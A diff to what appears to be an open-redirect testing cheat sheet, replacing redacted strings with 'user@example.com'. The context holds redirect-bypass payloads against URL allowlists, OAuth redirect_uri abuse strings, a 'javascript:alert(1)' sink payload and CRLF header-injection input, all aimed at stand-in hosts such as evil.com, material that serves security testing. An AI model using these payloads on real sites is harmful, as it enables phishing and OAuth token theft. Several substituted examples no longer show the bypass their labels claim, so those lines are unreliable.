@@ -61,7 +61,7 @@ document.location = input
 | Checks if URL starts with `/` | `//evil.com` (protocol-relative) |
 | Checks domain contains `trusted.com` | `evil.com?trusted.com` or `trusted.com.evil.com` |
 | Blocks `http://` | `//evil.com`, `https://evil.com`, `\/\/evil.com` |
-| Checks URL starts with `https://trusted.com` | `https://<EMAIL-REDACTED>` (userinfo) |
+| Checks URL starts with `https://trusted.com` | `https://user@example.com` (userinfo) |
 | Regex `^/[^/]` (relative only) | `/\evil.com` (backslash treated as path in some browsers) |
 | Django `endswith('target.com')` | `http://evil.com/www.target.com` — URL path ends with target domain |
 | Whitelist by domain suffix | Subdomain takeover on `*.trusted.com` |
@@ -71,7 +71,7 @@ document.location = input
 //evil.com
 
 # Userinfo bypass:
-https://<EMAIL-REDACTED>
+https://user@example.com
 
 # Backslash trick:
 /\evil.com
@@ -90,7 +90,7 @@ https://link.target.com/?url=http://evil.com
 # Special character confusion:
 http://evil.com#@trusted.com        # fragment as authority
 http://evil.com?trusted.com         # query string confusion
-http://<EMAIL-REDACTED>      # null byte truncation
+http://user@example.com      # null byte truncation
 
 # Tab/newline in URL (browser ignores whitespace):
 java%09script:alert(1)
@@ -140,7 +140,7 @@ When server follows redirects:
 □ Identify all URL parameters that trigger redirects
 □ Test external domain: ?url=https://evil.com
 □ Test protocol-relative: ?url=//evil.com
-□ Test userinfo bypass: ?url=https://<EMAIL-REDACTED>
+□ Test userinfo bypass: ?url=https://user@example.com
 □ Test backslash: ?url=/\evil.com
 □ Test JavaScript sink: ?url=javascript:alert(1) (DOM-based)
 □ Check OAuth flows for redirect_uri open redirect
@@ -241,7 +241,7 @@ If redirect_uri points to open redirect endpoint:
 ```text
 redirect_uri=https://target.com/callback/../open-redirect?url=evil.com
 redirect_uri=https://target.com/callback?next=https://evil.com
-redirect_uri=https://target.com/<EMAIL-REDACTED>
+redirect_uri=https://target.com/user@example.com
 redirect_uri=https://target.com/callback/../../redirect
 redirect_uri=https://target.com/callback#@evil.com
 ```
@@ -320,11 +320,11 @@ When a redirect validation function parses the URL differently from the browser 
 → Browser: navigates to attacker.com (@ is userinfo delimiter)
 → Validator sees "target.com" in the string → passes allowlist check
 
-//<EMAIL-REDACTED>
+//user@example.com
 → Browser: userinfo=target.com, host=attacker.com
 → Validator checks "starts with target.com" → passes
 
-https://<EMAIL-REDACTED>
+https://user@example.com
 → URL-decoded: target.com/ as userinfo, host=attacker.com
 ```
 
@@ -376,6 +376,6 @@ https://attacker．com    (U+FF0E fullwidth full stop)
 | `//evil.com` | Relative path | `https://evil.com` |
 | `\/\/evil.com` | Path `\/\/evil.com` | `https://evil.com` |
 | `//evil.com\@target.com` | Contains `target.com` | `https://evil.com` |
-| `//<EMAIL-REDACTED>` | Starts with `target.com` | `https://evil.com` |
+| `//user@example.com` | Starts with `target.com` | `https://evil.com` |
 | `/%0d%0aLocation: https://evil.com` | Path string | Header injection → redirect |
 | `//evil%252ecom` | `evil%2ecom` (not a domain) | `evil.com` (after double decode) |
